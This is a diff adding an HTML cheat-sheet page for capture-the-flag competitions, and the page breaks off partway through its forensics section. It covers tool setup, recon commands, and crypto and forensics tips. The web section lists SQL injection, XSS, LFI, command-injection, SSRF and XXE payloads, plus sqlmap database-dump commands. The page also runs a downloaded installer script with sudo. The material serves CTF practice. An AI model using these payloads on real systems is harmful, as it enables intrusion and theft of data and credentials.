@@ -1,0 +1,893 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CTF Field Manual — Offline Toolkit (Kali + Arch/Omarchy)</title>
+<style>
+  :root{
+    /* Wiz-style enterprise console: light grey page, white app + cards, one solid blue accent */
+    --bg:#eef1f5; --panel:#ffffff; --bg2:#ffffff; --bg3:#f4f6f9; --fg:#1f2430; --dim:#707888;
+    --acc:#1a5fe0; --acc-soft:#e9f0fd; --acc2:#7a4bd0; --warn:#b07400; --red:#c0392b; --pur:#7a4bd0;
+    --border:#e7eaf0; --code:#141622;
+    --sans:"Adwaita Sans","Inter","Segoe UI Variable Text","Segoe UI",system-ui,"Noto Sans",sans-serif;
+    --mono:"IosevkaTerm Nerd Font","JetBrains Mono","Cascadia Code",ui-monospace,"DejaVu Sans Mono",monospace;
+  }
+  *{box-sizing:border-box}
+  html{scroll-behavior:smooth}
+  body{margin:0;background:var(--bg);color:var(--fg);
+       font:15px/1.62 var(--sans);-webkit-font-smoothing:antialiased;text-rendering:optimizeLegibility}
+  /* app frame */
+  .app{max-width:1200px;margin:22px auto;background:var(--panel);border:1px solid var(--border);
+       border-radius:16px;overflow:hidden;box-shadow:0 10px 44px rgba(20,30,60,.08)}
+  .topbar{height:46px;background:var(--acc);display:flex;align-items:center;gap:10px;padding:0 18px}
+  .tb-logo{color:#fff;font-size:15px;line-height:1}
+  .tb-title{color:#eaf1ff;font-size:12px;font-weight:600;letter-spacing:.02em}
+  .shell{display:flex;align-items:stretch}
+  /* sidebar */
+  .side{width:236px;flex:none;border-right:1px solid var(--border);padding:16px 14px}
+  .side-for{display:flex;align-items:center;gap:7px;font-size:12px;color:var(--dim);padding:4px 10px 12px}
+  .side-for b{color:var(--fg);font-weight:600}
+  .side-label{font-size:11px;letter-spacing:.07em;text-transform:uppercase;color:#99a0b0;padding:12px 10px 6px}
+  nav{display:flex;flex-direction:column;gap:2px}
+  nav a{display:flex;align-items:center;gap:11px;font-size:13.5px;color:#3a4150;text-decoration:none;
+        padding:8px 10px;border-radius:9px;transition:.1s;white-space:nowrap}
+  nav a .ico{width:18px;height:18px;flex:none;color:#8a92a4;display:inline-flex}
+  nav a .ico svg{width:18px;height:18px}
+  nav a:hover{background:#f3f5f9}
+  nav a.active{background:var(--acc-soft);color:var(--acc);font-weight:600}
+  nav a.active .ico{color:var(--acc)}
+  /* content column */
+  .content{flex:1;min-width:0;padding:22px 30px 64px}
+  .chead{display:flex;align-items:center;gap:12px;flex-wrap:wrap}
+  #q{flex:1;min-width:220px;background:var(--bg3);border:1px solid var(--border);
+     color:var(--fg);padding:9px 14px;border-radius:10px;font-size:14px;outline:none}
+  #q:focus{border-color:var(--acc);background:#fff;box-shadow:0 0 0 3px rgba(26,95,224,.12)}
+  #count{color:var(--dim);font-size:12px;white-space:nowrap}
+  main{padding:0}
+  section{margin:34px 0 0;scroll-margin-top:16px}
+  section:first-child{margin-top:26px}
+  .sh{display:flex;align-items:center;gap:11px;margin:0 0 16px}
+  .sh h2{font-size:22px;margin:0;font-weight:700;letter-spacing:-.02em}
+  .sh .n{display:none}                 /* clean console look: no number chips */
+  .sh .d{margin-left:auto;font-size:12px;color:var(--dim)}
+  .grid{display:grid;grid-template-columns:1fr;gap:16px}
+  .card{background:var(--panel);border:1px solid var(--border);border-radius:12px;padding:18px 20px;overflow:hidden}
+  .card.wide{grid-column:1/-1}
+  .card h3{margin:0 0 11px;font-size:14px;color:var(--fg);font-weight:600;display:flex;align-items:center;gap:8px}
+  .card h3 .tag{margin-left:auto;font:10px var(--mono);color:var(--dim);background:var(--bg3);padding:2px 7px;border-radius:5px}
+  .card p{margin:0 0 10px;font-size:13px;color:var(--dim)}
+  pre{position:relative;background:var(--code);border:1px solid #262838;border-radius:12px;
+      margin:7px 0;padding:10px 34px 10px 12px;overflow:auto}
+  code{font:12.5px/1.55 var(--mono);color:#e6edf3;white-space:pre}
+  pre .cp{position:absolute;top:5px;right:5px;background:var(--bg3);border:1px solid var(--border);
+          color:var(--dim);font-size:10px;padding:2px 6px;border-radius:5px;cursor:pointer;opacity:.5}
+  pre:hover .cp{opacity:1}
+  pre .cp:hover,pre .cp.ok{color:var(--acc);border-color:var(--acc)}
+  .cmt{color:#6a9955}
+  table{width:100%;border-collapse:collapse;font-size:13px;margin:6px 0}
+  th,td{padding:9px 12px;text-align:left;vertical-align:top;border-bottom:1px solid var(--border)}
+  th{color:#8a92a4;font-size:11px;font-weight:600;letter-spacing:.04em;text-transform:uppercase}
+  tr:last-child td{border-bottom:none}
+  td code{color:#b23a2e;font-size:12px;white-space:normal}
+  td b{color:var(--fg);font-weight:600}
+  kbd{background:var(--bg3);border:1px solid var(--border);border-bottom-width:2px;border-radius:4px;padding:0 5px;font:11px var(--mono)}
+  .warn{color:var(--warn)} .red{color:var(--red)} .acc{color:var(--acc)} .pur{color:var(--pur)}
+  .callout{background:#f1f6ff;border-left:3px solid var(--acc);padding:11px 14px;border-radius:8px;font-size:13px;margin:8px 0;color:#38414f}
+  /* install-source badges */
+  .b{display:inline-block;font:10px/1.4 var(--mono);padding:0 5px;border-radius:4px;border:1px solid;white-space:nowrap}
+  .b.apt{color:#e06c75;border-color:#e06c7555}
+  .b.arch{color:#58a6ff;border-color:#58a6ff55}
+  .b.aur{color:#bc8cff;border-color:#bc8cff55}
+  .b.pip{color:#ffd866;border-color:#ffd86655}
+  .b.go{color:#2bb6c6;border-color:#2bb6c655}
+  .b.gem{color:#e06c75;border-color:#e06c7555}
+  .b.git{color:#8b949e;border-color:#8b949e55}
+  .b.gui{color:#3fb950;border-color:#3fb95055}
+  .b.web{color:#d29922;border-color:#d2992255}
+  .legend{display:flex;gap:6px;flex-wrap:wrap;font-size:11px;color:var(--dim);align-items:center}
+  .nohit{display:none!important}
+  #empty{display:none;text-align:center;color:var(--dim);padding:60px 20px;font-size:15px}
+  footer{max-width:1200px;margin:0 auto;padding:14px 30px 34px;color:var(--dim);font-size:12px}
+  ::-webkit-scrollbar{height:9px;width:9px}
+  ::-webkit-scrollbar-thumb{background:var(--border);border-radius:5px}
+  /* target control row + live runner */
+  .runctl{display:flex;align-items:center;gap:10px;flex-wrap:wrap;margin:14px 0 2px;padding:12px 14px;
+          background:var(--bg3);border:1px solid var(--border);border-radius:12px}
+  .runctl .lbl{font:11px var(--mono);color:var(--dim);letter-spacing:.08em}
+  #tgt{flex:1;min-width:230px;background:#fff;border:1px solid var(--border);
+       color:var(--acc);padding:9px 13px;border-radius:9px;font:13px var(--mono);outline:none}
+  #tgt:focus{border-color:var(--acc);box-shadow:0 0 0 3px rgba(26,95,224,.12)}
+  #tgt::placeholder{color:var(--dim)}
+  .mode{font:11px var(--mono);padding:5px 11px;border-radius:20px;border:1px solid var(--border);
+        color:var(--dim);background:#fff;white-space:nowrap}
+  .mode.host{color:var(--acc);border-color:var(--acc);background:var(--acc-soft)}
+  .mode.file{color:var(--acc2);border-color:var(--acc2);background:#f3edfc}
+  .runbtns{display:flex;gap:6px}
+  .rb{font:12px var(--mono);color:var(--dim);background:#fff;border:1px solid var(--border);
+      border-radius:9px;padding:8px 13px;cursor:pointer;white-space:nowrap;opacity:.55;transition:.12s}
+  .rb.go{opacity:1;color:var(--acc);border-color:var(--acc);background:var(--acc-soft)}  /* matches your target */
+  .rb.go:hover{background:var(--acc);color:#fff}
+  .hint{flex-basis:100%;font:12px var(--mono);color:var(--dim)}
+  .hint b.host{color:var(--acc)} .hint b.file{color:var(--acc2)}
+  #run{position:fixed;left:0;right:0;bottom:0;z-index:30;background:var(--code);
+       border-top:1px solid var(--border);max-height:45vh;display:none;flex-direction:column}
+  #run.on{display:flex}
+  #runbar{display:flex;align-items:center;gap:10px;padding:6px 14px;border-bottom:1px solid #3a3d41;
+          font:12px var(--mono);color:#a6adb4;background:#2a2c2f}
+  #runbar b{color:var(--acc)}
+  #runbar .x{margin-left:auto;cursor:pointer;color:var(--dim);border:1px solid var(--border);
+             border-radius:5px;padding:2px 8px}
+  #runbar .x:hover{color:var(--red);border-color:var(--red)}
+  #term{margin:0;overflow:auto;padding:10px 14px;font:12px/1.5 var(--mono);color:#e6edf3;
+        white-space:pre-wrap;flex:1}
+  @media(max-width:780px){
+    .app{margin:0;border:none;border-radius:0}
+    .shell{flex-direction:column}
+    .side{width:auto;border-right:none;border-bottom:1px solid var(--border)}
+    nav{flex-direction:row;flex-wrap:wrap}
+    nav a{font-size:12.5px;padding:6px 10px}
+    .content{padding:18px 16px 60px}
+  }
+</style>
+<script>window.CTFKIT_TOKEN="__CTFKIT_TOKEN__";</script>
+</head>
+<body>
+<div class="app">
+  <div class="topbar"><span class="tb-logo">⚑</span><span class="tb-title">CTF Field Kit</span></div>
+  <div class="shell">
+    <aside class="side">
+      <div class="side-for">for <b>CTF Field Kit</b></div>
+      <div class="side-label">Arsenal</div>
+      <nav id="nav"></nav>
+    </aside>
+    <div class="content">
+      <div class="chead">
+        <input id="q" type="search" placeholder="Search tools, commands, payloads…  (press /)" autocomplete="off">
+        <span id="count"></span>
+      </div>
+      <div class="runctl">
+        <span class="lbl">TARGET</span>
+        <input id="tgt" type="text" autocomplete="off" spellcheck="false"
+               placeholder="a host/URL (10.10.11.23, box.htb) or a file/dir (chall.png, ./dump/)">
+        <span id="mode" class="mode">—</span>
+        <div class="runbtns">
+          <button class="rb" data-cmd="recon">▶ recon</button>
+          <button class="rb" data-cmd="recon" data-quick="1">▶ quick</button>
+          <button class="rb" data-cmd="triage">▶ triage</button>
+        </div>
+        <span id="tgthint" class="hint">type a target — it fills into every command below, and the matching ▶ button runs it</span>
+      </div>
+
+<main id="main">
+
+<!-- ========== HOW IT WORKS ========== -->
+<section id="how" data-cat="How it works start guide recon.sh usage distro">
+  <div class="sh"><span class="n">★</span><h2>How this kit works</h2><span class="d">read me first</span></div>
+  <div class="grid">
+    <div class="card wide" data-k="how it works three files toolkit recon setup script start here workflow">
+      <h3>Three files, one workflow</h3>
+      <table>
+        <tr><th>File</th><th>What it is</th><th>When</th></tr>
+        <tr><td><code>setup.sh</code></td><td>Cross-distro installer (Kali apt + Arch/Omarchy pacman/AUR). Installs the arsenal, pip/go/gem tools, clones offline refs, updates nuclei templates.</td><td><b>Tonight, with internet</b></td></tr>
+        <tr><td><code>ctf-toolkit.html</code></td><td>This page. Searchable arsenal + cheats, 100% offline. Type a <b class="acc">target</b> (top-right) → it fills into every command below for instant copy.</td><td>Open on a 2nd screen during the CTF</td></tr>
+        <tr><td><code>server.py</code></td><td>Optional local runner (stdlib only). Serves this page and makes the <b class="acc">▶ Run</b> buttons execute <code>recon.sh</code>/<code>triage.sh</code> live, streamed into a terminal pane here.</td><td>When you want 1-click runs</td></tr>
+        <tr><td><code>recon.sh</code></td><td>Automated recon chain for a host/URL: subdomains → ports → web → SQLi.</td><td>Per web challenge / box</td></tr>
+        <tr><td><code>triage.sh</code></td><td>Automated first-pass for a file/dir: identify, metadata, strings, carve, stego, flag-grep.</td><td>Per forensics/stego file</td></tr>
+      </table>
+      <pre><code><span class="cmt"># 1. tonight (needs internet):</span>
+chmod +x setup.sh recon.sh triage.sh server.py
+./setup.sh                 <span class="cmt"># auto-detects apt vs pacman</span>
+
+<span class="cmt"># 2a. at the CTF — run from the terminal:</span>
+./recon.sh http://10.10.11.23
+./recon.sh target.htb -q   <span class="cmt"># quick pass (skips sqlmap/nikto)</span>
+./triage.sh suspicious.png <span class="cmt"># forensics/stego file</span>
+
+<span class="cmt"># 2b. ...or 1-click from this page:</span>
+./server.py                <span class="cmt"># open the printed http://127.0.0.1 URL,</span>
+                           <span class="cmt"># type a target, hit ▶ recon / ▶ triage</span></code></pre>
+      <div class="legend"><b>Install badges:</b>
+        <span class="b apt">apt</span>Kali/Debian
+        <span class="b arch">pac</span>Arch repo
+        <span class="b aur">AUR</span>yay/paru
+        <span class="b pip">pip</span>
+        <span class="b go">go</span>
+        <span class="b gem">gem</span>
+        <span class="b git">git</span>clone
+        <span class="b gui">GUI</span>
+        <span class="b web">web</span>browser/offline-html
+      </div>
+    </div>
+    <div class="card" data-k="recon.sh pipeline stages nmap ffuf katana nuclei sqlmap how chain works output summary">
+      <h3>What <code>recon.sh</code> does, in order</h3>
+      <ol style="margin:0;padding-left:18px;font-size:12.5px;color:var(--dim)">
+        <li><b class="acc">nmap</b> — full-port + service/version + default scripts</li>
+        <li><b class="acc">httpx/whatweb</b> — tech fingerprint, headers, robots.txt</li>
+        <li><b class="acc">ffuf→ferox→gobuster</b> — content discovery (first one found)</li>
+        <li><b class="acc">katana</b> — crawl, harvest URLs <i>with params</i></li>
+        <li><b class="acc">nuclei</b> — template scan (your offline templates)</li>
+        <li><b class="acc">sqlmap</b> — auto-tests the harvested params</li>
+        <li><b class="acc">nikto</b> — server misconfig sweep</li>
+      </ol>
+      <p style="margin-top:9px">Each tool is optional — missing ones are skipped, not fatal. Results land in <code>recon-&lt;host&gt;/</code>; read <code>00-summary.txt</code> first.</p>
+    </div>
+    <div class="card" data-k="distro kali omarchy arch blackarch pacman apt difference notes">
+      <h3>Kali vs Omarchy/Arch</h3>
+      <p>Everything here runs on both. Differences:</p>
+      <table>
+        <tr><td><b>Kali</b></td><td>most tools preinstalled; <code>apt install</code> for the rest</td></tr>
+        <tr><td><b>Arch/Omarchy</b></td><td>repo + <b>AUR</b> (yay/paru); for the long tail enable <b class="pur">BlackArch</b> (2800+ tools via pacman)</td></tr>
+      </table>
+      <p>Language tools (<span class="b pip">pip</span><span class="b go">go</span><span class="b gem">gem</span>) install identically on both — that's why the ProjectDiscovery + pwntools path is distro-proof.</p>
+    </div>
+  </div>
+</section>
+
+<!-- ========== 0 SETUP ========== -->
+<section id="setup" data-cat="Setup install pre-ctf kali arch pacman apt blackarch offline">
+  <div class="sh"><span class="n">00</span><h2>Setup</h2><span class="d">do tonight, with internet</span></div>
+  <div class="grid">
+    <div class="card" data-k="kali apt install core tools debian">
+      <h3>Kali / Debian <span class="tag">apt</span></h3>
+      <pre><code>sudo apt update &amp;&amp; sudo apt install -y \
+  nmap ffuf gobuster feroxbuster nikto whatweb \
+  sqlmap seclists wordlists exiftool binwalk \
+  foremost steghide john hashcat hydra gdb \
+  radare2 ltrace strace wireshark python3-pip \
+  golang-go ruby git jq xxd
+sudo gem install zsteg
+pip install pwntools ropper</code></pre>
+    </div>
+    <div class="card" data-k="arch omarchy pacman yay aur install blackarch strap">
+      <h3>Omarchy / Arch <span class="tag">pacman + AUR</span></h3>
+      <pre><code><span class="cmt"># repo tools</span>
+sudo pacman -S --needed nmap sqlmap binwalk \
+  foremost john hashcat gdb radare2 strace \
+  wireshark-qt python-pip go ruby git jq \
+  perl-image-exiftool
+
+<span class="cmt"># AUR (needs yay or paru)</span>
+yay -S ffuf gobuster feroxbuster nikto whatweb \
+  steghide stegseek hydra seclists ropper
+
+<span class="cmt"># long tail: enable BlackArch</span>
+curl -O https://blackarch.org/strap.sh
+sudo bash strap.sh &amp;&amp; sudo pacman -Syu
+<span class="cmt"># then: pacman -S &lt;tool&gt;  (2800+ available)</span></code></pre>
+    </div>
+    <div class="card" data-k="cross distro language pip go gem same both setup.sh">
+      <h3>Distro-proof (both) <span class="tag">setup.sh does all this</span></h3>
+      <pre><code><span class="cmt"># identical on Kali and Arch:</span>
+pip install pwntools ropper hashid
+gem install zsteg
+go install github.com/projectdiscovery/httpx/cmd/httpx@latest
+go install github.com/projectdiscovery/katana/cmd/katana@latest
+go install github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest
+export PATH="$PATH:$(go env GOPATH)/bin"</code></pre>
+    </div>
+    <div class="card" data-k="phone home update nuclei templates searchsploit rockyou critical online">
+      <h3>Update what phones home <span class="tag">critical</span></h3>
+      <pre><code>nuclei -update-templates   <span class="cmt"># MUST be online</span>
+searchsploit -u            <span class="cmt"># offline exploit-db</span>
+sudo updatedb              <span class="cmt"># locate works</span>
+gunzip /usr/share/wordlists/rockyou.txt.gz</code></pre>
+      <div class="callout">None of these work at a blocked venue unless you run them <b>tonight</b>.</div>
+    </div>
+    <div class="card" data-k="offline stash clone repos payloadsallthethings seclists peass gtfobins rsactftool cyberchef">
+      <h3>Offline reference stash</h3>
+      <pre><code>mkdir ~/ctf-refs &amp;&amp; cd ~/ctf-refs
+git clone --depth 1 https://github.com/swisskyrepo/PayloadsAllTheThings
+git clone --depth 1 https://github.com/carlospolop/PEASS-ng
+git clone --depth 1 https://github.com/GTFOBins/GTFOBins.github.io
+git clone --depth 1 https://github.com/RsaCtfTool/RsaCtfTool
+git clone --depth 1 https://github.com/danielmiessler/SecLists
+<span class="cmt"># + CyberChef standalone .html from its GitHub releases</span></code></pre>
+    </div>
+    <div class="card" data-k="sanity test verify check installed before leave">
+      <h3>Sanity test before you leave</h3>
+      <pre><code>./recon.sh http://scanme.nmap.org -q
+<span class="cmt"># confirm no "tool not installed" warnings</span>
+<span class="cmt"># for anything you need. scanme.nmap.org is</span>
+<span class="cmt"># explicitly ok to scan.</span></code></pre>
+    </div>
+  </div>
+</section>
+
+<!-- ========== 1 METHOD ========== -->
+<section id="method" data-cat="Methodology approach workflow loop">
+  <div class="sh"><span class="n">01</span><h2>Methodology</h2></div>
+  <div class="grid">
+    <div class="card wide" data-k="method loop enumerate read everything flag grep timebox notes encoded">
+      <h3>The loop that wins</h3>
+      <ol style="margin:0;padding-left:20px;font-size:13px;color:var(--dim)">
+        <li><b class="acc">Enumerate harder than feels reasonable</b> — most solves are "didn't look there yet".</li>
+        <li><b class="acc">Read everything</b> — HTML comments, robots.txt, JS, headers, cookies, 404s, file metadata.</li>
+        <li><b class="acc">Timebox</b> — stuck 30 min? note it, switch category, return.</li>
+        <li><b class="acc">The flag is a grep target</b> — <code>flag{} ctf{} picoCTF{}</code>.</li>
+        <li><b class="acc">Everything is encoded until proven encrypted</b> — base64/hex/rot first.</li>
+        <li><b class="acc">Keep per-challenge notes</b> — tried, hints, creds.</li>
+      </ol>
+    </div>
+  </div>
+</section>
+
+<!-- ========== 2 WEB ========== -->
+<section id="web" data-cat="Web http sqli xss lfi ssti ssrf burp">
+  <div class="sh"><span class="n">02</span><h2>Web</h2></div>
+  <div class="grid">
+    <div class="card wide" data-k="web arsenal burp zap sqlmap commix xsser ffuf wfuzz gobuster dirsearch nuclei katana whatweb postman nikto tools">
+      <h3>Arsenal</h3>
+      <table>
+        <tr><th>Tool</th><th>Does</th><th>Get</th></tr>
+        <tr><td><b>BurpSuite</b></td><td>intercepting proxy — Repeater, Intruder, Decoder. Your main web tool.</td><td><span class="b apt">apt</span><span class="b aur">AUR</span><span class="b gui">GUI</span></td></tr>
+        <tr><td><b>OWASP ZAP</b></td><td>open-source Burp alternative + active scanner</td><td><span class="b apt">apt</span><span class="b aur">AUR</span><span class="b gui">GUI</span></td></tr>
+        <tr><td><b>ffuf / wfuzz</b></td><td>content &amp; parameter fuzzing</td><td><span class="b apt">apt</span><span class="b aur">AUR</span></td></tr>
+        <tr><td><b>gobuster / dirsearch / feroxbuster</b></td><td>dir &amp; vhost brute (feroxbuster recurses)</td><td><span class="b apt">apt</span><span class="b aur">AUR</span></td></tr>
+        <tr><td><b>katana / hakrawler</b></td><td>crawl, pull endpoints from JS</td><td><span class="b go">go</span></td></tr>
+        <tr><td><b>nuclei</b></td><td>template scanner — known CVEs, exposures, misconfigs</td><td><span class="b go">go</span></td></tr>
+        <tr><td><b>whatweb / httpx</b></td><td>tech fingerprint, titles, status</td><td><span class="b apt">apt</span><span class="b go">go</span></td></tr>
+        <tr><td><b>sqlmap</b></td><td>automated SQL injection + dump</td><td><span class="b apt">apt</span><span class="b arch">pac</span></td></tr>
+        <tr><td><b>commix</b></td><td>automated command injection</td><td><span class="b apt">apt</span><span class="b aur">AUR</span></td></tr>
+        <tr><td><b>XSSer</b></td><td>automated XSS finder</td><td><span class="b apt">apt</span><span class="b aur">AUR</span></td></tr>
+        <tr><td><b>Postman / curl</b></td><td>craft/replay API requests</td><td><span class="b gui">GUI</span></td></tr>
+      </table>
+    </div>
+    <div class="card wide" data-k="recon chain ffuf katana nuclei whatweb curl robots vhost subdomain fuzz commands">
+      <h3>Recon commands <span class="tag">recon.sh automates</span></h3>
+      <pre><code>whatweb http://target ; curl -skI http://target
+curl -sk http://target/robots.txt
+ffuf -u http://target/FUZZ -w raft-medium-directories.txt -ac -mc 200,301,302,401,403
+ffuf -u http://target/FUZZ -w raft-medium-files.txt -e .php,.txt,.bak,.zip,.old -ac
+katana -u http://target -d 3 -jc
+nuclei -u http://target -severity medium,high,critical
+<span class="cmt"># vhost fuzz (add host to /etc/hosts first):</span>
+ffuf -u http://target -H "Host: FUZZ.target.htb" -w subdomains-top1million-5000.txt -fs &lt;baseline&gt;</code></pre>
+    </div>
+    <div class="card" data-k="look first admin git env backup dumper source map">
+      <h3>Look for first</h3>
+      <p><code>/admin /login /dev /backup /.git /.env /api /phpinfo.php /server-status</code></p>
+      <pre><code>pip install git-dumper
+git-dumper http://target/.git/ out/
+<span class="cmt"># also .js.map, .bak/.old/~, .DS_Store</span></code></pre>
+    </div>
+    <div class="card wide" data-k="sql injection sqlmap union auth bypass dump database order by">
+      <h3>SQL Injection</h3>
+      <pre><code><span class="cmt"># auth bypass:</span>
+' OR '1'='1'-- -   admin'-- -   ' OR 1=1#
+sqlmap -u "http://target/item?id=1" --batch --dbs
+sqlmap -u "..." -D db --tables ; sqlmap -u "..." -D db -T users --dump
+sqlmap -r request.txt --batch --level=3 --risk=2
+<span class="cmt"># manual UNION:</span>
+' ORDER BY 5-- -
+' UNION SELECT null,version(),database(),user(),5-- -</code></pre>
+    </div>
+    <div class="card wide" data-k="xss lfi rfi command injection ssti ssrf idor xxe jwt deserialization payloads">
+      <h3>Bug payload starters <span class="tag">full list: PayloadsAllTheThings</span></h3>
+      <table>
+        <tr><th>Bug</th><th>Try</th></tr>
+        <tr><td>XSS</td><td><code>&lt;script&gt;alert(1)&lt;/script&gt;</code> · <code>"&gt;&lt;img src=x onerror=alert(1)&gt;</code> · <code>&lt;svg onload=alert(1)&gt;</code></td></tr>
+        <tr><td>LFI</td><td><code>?file=../../../../etc/passwd</code> · <code>php://filter/convert.base64-encode/resource=index.php</code></td></tr>
+        <tr><td>Cmd inj</td><td><code>; id</code> · <code>| id</code> · <code>$(id)</code> · <code>%0a id</code></td></tr>
+        <tr><td>SSTI</td><td><code>{{7*7}}</code> → 49? <code>{{config}}</code> · <code>{{''.__class__...}}</code></td></tr>
+        <tr><td>SSRF</td><td><code>?url=http://127.0.0.1</code> · <code>http://169.254.169.254/</code></td></tr>
+        <tr><td>IDOR</td><td>change <code>id=1</code>→<code>2</code> in URL/body/cookie</td></tr>
+        <tr><td>XXE</td><td><code>&lt;!DOCTYPE x [&lt;!ENTITY e SYSTEM "file:///etc/passwd"&gt;]&gt;</code> → <code>&amp;e;</code></td></tr>
+        <tr><td>JWT</td><td><code>alg:none</code> · weak secret (<code>john</code>) · RS256→HS256</td></tr>
+      </table>
+    </div>
+  </div>
+</section>
+
+<!-- ========== 3 CRYPTO ========== -->
+<section id="crypto" data-cat="Crypto rsa hash xor cipher cyberchef sage z3">
+  <div class="sh"><span class="n">03</span><h2>Crypto</h2></div>
+  <div class="grid">
+    <div class="card wide" data-k="crypto arsenal cyberchef rsactftool featherduster xortool yafu msieve quipqiup sage z3 pkcrack factordb hashcat john tools">
+      <h3>Arsenal</h3>
+      <table>
+        <tr><th>Tool</th><th>Does</th><th>Get</th></tr>
+        <tr><td><b>CyberChef</b></td><td>offline encode/decode/crypto swiss-army. "Magic" auto-detects.</td><td><span class="b web">web</span></td></tr>
+        <tr><td><b>RsaCtfTool</b></td><td>throws every RSA attack at a weak key automatically</td><td><span class="b git">git</span></td></tr>
+        <tr><td><b>FeatherDuster</b></td><td>automated analysis for unknown classical crypto</td><td><span class="b git">git</span></td></tr>
+        <tr><td><b>XORTool</b></td><td>guesses XOR key length &amp; key</td><td><span class="b pip">pip</span></td></tr>
+        <tr><td><b>yafu / msieve / factordb</b></td><td>integer factorization (RSA n → p,q)</td><td><span class="b aur">AUR</span><span class="b web">web</span></td></tr>
+        <tr><td><b>quipqiup</b></td><td>substitution-cipher solver</td><td><span class="b web">web</span></td></tr>
+        <tr><td><b>SageMath / z3</b></td><td>heavy math, lattice, constraint solving</td><td><span class="b apt">apt</span><span class="b pip">pip</span></td></tr>
+        <tr><td><b>hashcat / John</b></td><td>crack hashes (GPU / CPU)</td><td><span class="b apt">apt</span><span class="b arch">pac</span></td></tr>
+        <tr><td><b>pkcrack</b></td><td>ZIP known-plaintext attack</td><td><span class="b aur">AUR</span></td></tr>
+      </table>
+    </div>
+    <div class="card" data-k="identify base64 hex rot morse decode quick">
+      <h3>Identify first</h3>
+      <pre><code>echo "SGVsbG8=" | base64 -d
+echo "48656c6c6f" | xxd -r -p
+echo "Uryyb" | tr 'A-Za-z' 'N-ZA-Mn-za-m'   <span class="cmt"># ROT13</span></code></pre>
+      <table>
+        <tr><th>Clue</th><th>Likely</th></tr>
+        <tr><td><code>=</code> pad</td><td>Base64</td></tr>
+        <tr><td>0-9a-f</td><td>Hex</td></tr>
+        <tr><td>32/40/64 chars</td><td>MD5/SHA1/SHA256</td></tr>
+        <tr><td><code>n e c</code></td><td>RSA</td></tr>
+      </table>
+    </div>
+    <div class="card" data-k="hash crack john hashcat mode md5 sha bcrypt rockyou hashid">
+      <h3>Cracking hashes</h3>
+      <pre><code>hashid '&lt;hash&gt;'
+john --wordlist=rockyou.txt hashes.txt
+hashcat -m 0 hash rockyou.txt
+<span class="cmt"># 0=MD5 100=SHA1 1400=SHA256</span>
+<span class="cmt"># 1800=sha512crypt 3200=bcrypt</span></code></pre>
+    </div>
+    <div class="card" data-k="rsa decrypt rsactftool n e c private pow long_to_bytes factor small e">
+      <h3>RSA</h3>
+      <pre><code>python3 RsaCtfTool.py --publickey key.pub --uncipher cipher
+python3 RsaCtfTool.py -n &lt;n&gt; -e &lt;e&gt; --uncipher &lt;c&gt; --private
+<span class="cmt"># have p,q:</span>
+from Crypto.Util.number import long_to_bytes, inverse
+d=inverse(e,(p-1)*(q-1)); print(long_to_bytes(pow(c,d,n)))</code></pre>
+      <p>Small <code>e=3</code>→cube root. Close primes→factor (yafu). Shared modulus / Wiener → RsaCtfTool handles it.</p>
+    </div>
+  </div>
+</section>
+
+<!-- ========== 4 FORENSICS ========== -->
+<section id="forensics" data-cat="Forensics file binwalk pcap wireshark volatility memory disk magic">
+  <div class="sh"><span class="n">04</span><h2>Forensics</h2></div>
+  <div class="grid">
+    <div class="card wide" data-k="forensics arsenal wireshark tshark volatility rekall binwalk foremost scalpel bulk_extractor exiftool autopsy sleuthkit aircrack testdisk photorec pdfid peepdf tools">
+      <h3>Arsenal</h3>
+      <table>
+        <tr><th>Tool</th><th>Does</th><th>Get</th></tr>
+        <tr><td><b>Wireshark / tshark</b></td><td>packet capture analysis; Follow Stream, Export Objects</td><td><span class="b apt">apt</span><span class="b arch">pac</span><span class="b gui">GUI</span></td></tr>
+        <tr><td><b>Volatility / Rekall</b></td><td>memory-dump forensics (processes, files, creds)</td><td><span class="b apt">apt</span><span class="b pip">pip</span></td></tr>
+        <tr><td><b>binwalk</b></td><td>find/extract embedded files &amp; firmware</td><td><span class="b apt">apt</span><span class="b arch">pac</span></td></tr>
+        <tr><td><b>foremost / scalpel</b></td><td>carve files by signature from blobs/disks</td><td><span class="b apt">apt</span><span class="b aur">AUR</span></td></tr>
+        <tr><td><b>bulk_extractor</b></td><td>pull emails/URLs/cards from raw data fast</td><td><span class="b apt">apt</span><span class="b aur">AUR</span></td></tr>
+        <tr><td><b>exiftool</b></td><td>read/write metadata (GPS, author, comments)</td><td><span class="b apt">apt</span><span class="b arch">pac</span></td></tr>
+        <tr><td><b>Autopsy / Sleuthkit</b></td><td>disk-image forensics (fls, icat)</td><td><span class="b apt">apt</span><span class="b aur">AUR</span></td></tr>
+        <tr><td><b>testdisk / photorec</b></td><td>recover deleted files/partitions</td><td><span class="b apt">apt</span><span class="b arch">pac</span></td></tr>
+        <tr><td><b>Aircrack-ng</b></td><td>WiFi capture cracking (WPA handshakes)</td><td><span class="b apt">apt</span><span class="b arch">pac</span></td></tr>
+        <tr><td><b>pdfid / peepdf / pdf-parser</b></td><td>dissect malicious/odd PDFs</td><td><span class="b apt">apt</span><span class="b aur">AUR</span></td></tr>
+      </table>
+    </div>
+    <div class="card" data-k="opening moves file strings binwalk foremost exiftool extract">
+      <h3>Opening moves (always)</h3>
+      <pre><code>file mystery               <span class="cmt"># START HERE</span>
+exiftool image.jpg
+strings -n 8 file | less   <span class="cmt"># -e l = UTF-16</span>
+binwalk file ; binwalk -e file
+foremost -i disk.img -o out/</code></pre>
+    </div>
+    <div class="card" data-k="magic bytes header signature png jpg zip elf fix corrupted hex">
+      <h3>Magic bytes <span class="tag">fix bad headers</span></h3>
+      <table>
+        <tr><td>PNG</td><td><code>89 50 4E 47 0D 0A 1A 0A</code></td></tr>
+        <tr><td>JPG</td><td><code>FF D8 FF</code></td></tr>
+        <tr><td>GIF</td><td><code>47 49 46 38</code></td></tr>
+        <tr><td>PDF</td><td><code>25 50 44 46</code></td></tr>
+        <tr><td>ZIP/docx</td><td><code>50 4B 03 04</code></td></tr>
+        <tr><td>ELF</td><td><code>7F 45 4C 46</code></td></tr>
+      </table>
+    </div>
+    <div class="card" data-k="pcap wireshark tshark follow tcp stream export objects http dns exfil">
+      <h3>PCAP</h3>
+      <pre><code>wireshark capture.pcap   <span class="cmt"># Follow TCP Stream;</span>
+                         <span class="cmt"># File&gt;Export Objects&gt;HTTP</span>
+tshark -r cap.pcap -Y http.request -T fields \
+   -e http.host -e http.request.uri
